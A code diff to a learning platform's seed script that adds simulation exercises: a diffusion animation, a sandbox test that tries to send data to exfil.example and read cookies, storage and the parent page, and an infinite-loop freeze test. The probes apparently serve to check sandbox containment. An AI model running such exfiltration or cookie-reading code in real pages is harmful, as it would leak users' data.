@@ -1,7 +1,7 @@
 import { deflateSync } from "node:zlib";
 import { withFixedIds, type Database } from "../db/database";
 import type { MediaStore } from "../services";
-import { exercises, exerciseInput } from "../exercises";
+import { exercises, exerciseInput, simulationInput } from "../exercises";
 import { media } from "../media";
 
 function crc32(buf: Buffer) {
@@ -117,4 +117,72 @@ async function seedPicture(db: Database, store: MediaStore, secret: string) {
   };
   await make({ title: "Order the steps of spreading", type: "ordering", instructions: "Put the steps in order.", prompt: "Arrange the steps.", fields: { step: ["Particles are crowded on one side", "Particles move at random", "Particles spread out evenly"] } });
   await make({ title: "Label the membrane", type: "label-diagram", instructions: "Drag each label onto the picture.", prompt: "Place the labels.", fields: { vizId: [up.id], labelText: ["Crowded side", "Membrane wall"], labelX: ["0.2", "0.5"], labelY: ["0.5", "0.5"] } });
+  await seedSimulations(db);
+}
+
+const DIFFUSION = `
+var g = simulation.canvas.getContext("2d"), W = simulation.canvas.width, H = simulation.canvas.height, ps = [], crossed = 0;
+function fill() { ps = []; for (var i = 0; i < simulation.settings.crowd; i++) ps.push({ x: Math.random() * (W / 2 - 10), y: Math.random() * H }); crossed = 0; }
+fill();
+simulation.onChange(fill);
+setInterval(function () {
+  g.fillStyle = "#FFFFFF"; g.fillRect(0, 0, W, H);
+  g.fillStyle = "#2E7D5B"; g.fillRect(W / 2 - 4, 0, 8, H);
+  g.fillStyle = "#C98A2B";
+  ps.forEach(function (p) {
+    var was = p.x < W / 2;
+    p.x = Math.min(W - 3, Math.max(3, p.x + (Math.random() - 0.4) * 6)); p.y = Math.min(H - 3, Math.max(3, p.y + (Math.random() - 0.5) * 6));
+    if (was && p.x > W / 2) crossed++;
+    g.beginPath(); g.arc(p.x, p.y, 3, 0, 7); g.fill();
+  });
+  simulation.report("Particles: " + ps.length + ", crossed so far: " + crossed);
+}, 120);
+`;
+
+/** A Simulation that tries to send data out and read what is not its own, and says what happened to each try. */
+const LEAKY = `
+var out = [], jobs = [];
+function note(name, v) { out.push(name + ": " + v); }
+jobs.push(fetch("https://exfil.example/steal?c=secret").then(function () { note("fetch", "SENT"); }, function () { note("fetch", "blocked"); }));
+jobs.push(new Promise(function (done) {
+  try {
+    var x = new XMLHttpRequest(); x.open("GET", "https://exfil.example/xhr"); x.onload = function () { note("xhr", "SENT"); done(); }; x.onerror = function () { note("xhr", "blocked"); done(); }; x.send();
+  } catch (e) { note("xhr", "blocked"); done(); }
+}));
+jobs.push(new Promise(function (done) {
+  try { var ws = new WebSocket("wss://exfil.example/ws"); ws.onopen = function () { note("websocket", "SENT"); done(); }; ws.onerror = function () { note("websocket", "blocked"); done(); }; } catch (e) { note("websocket", "blocked"); done(); }
+}));
+try { importScripts("https://exfil.example/more.js"); note("import", "SENT"); } catch (e) { note("import", "blocked"); }
+try { note("cookie", document.cookie ? "READ " + document.cookie : "empty"); } catch (e) { note("cookie", "no access"); }
+try { note("parent", self.parent.document.title ? "READ" : "empty"); } catch (e) { note("parent", "no access"); }
+try { note("storage", localStorage.length >= 0 ? "READ" : ""); } catch (e) { note("storage", "no access"); }
+try { note("eval", eval("1 + 1") === 2 ? "RAN" : ""); } catch (e) { note("eval", "blocked"); }
+note("origin", String(self.origin));
+Promise.all(jobs).then(function () { out.sort(); simulation.report(out.join(" | ")); });
+`;
+
+/** A Simulation that never gives control back. */
+const FROZEN = `while (true) {}`;
+
+/**
+ * Check mode: published Simulation Exercises in the Membranes Module, so the Exercise page has one to run:
+ * a small diffusion model, one that tries to leak, and one that freezes. Their ids come after the others.
+ */
+export async function seedSimulations(db: Database) {
+  const mod = (await db.query<{ id: string }>("SELECT id FROM modules WHERE name = 'Membranes' LIMIT 1"))[0];
+  if (!mod) return;
+  const x = exercises(db);
+  const make = async (title: string, prompt: string, code: string, adjustable: unknown[], questions: unknown[]) => {
+    const r = simulationInput({ title, prompt, instructions: "Run the simulation, change the setting, then answer.", simulation: { code, adjustable }, questions, correctFeedback: "Well observed.", incorrectFeedback: "Run it again and watch the particles." });
+    if (!r.ok) throw new Error(r.error);
+    const e = await x.create({ moduleId: mod.id }, r.value);
+    if (e) await x.publish(e.id);
+  };
+  await make(
+    "Trace the transport path", "Watch the particles move across the membrane, then answer.", DIFFUSION,
+    [{ id: "crowd", label: "Particles on the crowded side", min: 10, max: 120, step: 10, value: 60 }],
+    [{ text: "More particles on one side makes more of them cross.", format: "true-false", truth: "true" }, { text: "What moves the particles across?", format: "choice", options: ["Random movement", "Sunlight"], correct: "0" }],
+  );
+  await make("Simulation that tries to leak", "This simulation tries to send data out and read the page.", LEAKY, [], [{ text: "Did the simulation say it could send data out?", format: "true-false", truth: "false" }]);
+  await make("Simulation that freezes", "This simulation never finishes starting.", FROZEN, [], [{ text: "The page still works when the simulation does not.", format: "true-false", truth: "true" }]);
 }
